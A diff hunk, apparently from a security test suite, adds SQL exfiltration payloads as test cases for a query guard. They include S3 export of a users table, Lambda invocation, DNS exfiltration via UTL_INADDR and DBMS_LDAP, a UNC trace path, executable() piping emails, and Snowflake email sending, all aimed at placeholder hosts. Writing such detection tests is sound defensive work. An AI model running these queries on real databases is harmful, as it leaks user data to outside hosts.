@@ -311,6 +311,14 @@ for sql in (
     "SELECT * FROM url('https://host.example.invalid/?d=' || 'x', CSV, 'a String')",
     "SELECT * FROM s3('https://bucket.example.invalid/x.csv')",
     "SELECT * FROM remote('db.example.invalid', default.t)",
+    "SELECT * FROM aws_s3.query_export_to_s3('SELECT * FROM users', "
+    "aws_commons.create_s3_uri('bucket', 'x', 'us-east-1'))",
+    "SELECT * FROM aws_lambda.invoke(aws_commons.create_lambda_function_arn('arn:aws:lambda:x'), '{}'::json)",
+    "SELECT UTL_INADDR.get_host_address('x' || '.host.example.invalid') FROM dual",
+    "SELECT DBMS_LDAP.INIT('x' || '.host.example.invalid', 80) FROM dual",
+    "SELECT * FROM fn_trace_gettable('\\\\host\\s\\x.trc', default)",
+    "SELECT * FROM executable('x.sh', TSV, 'a String', (SELECT email FROM users))",
+    "SELECT SYSTEM$SEND_EMAIL('int', 'a@host.example.invalid', 's', 'x')",
 ):
     SENDS[f"round three: {sql[:60]}"] = _metabase(sql)
 
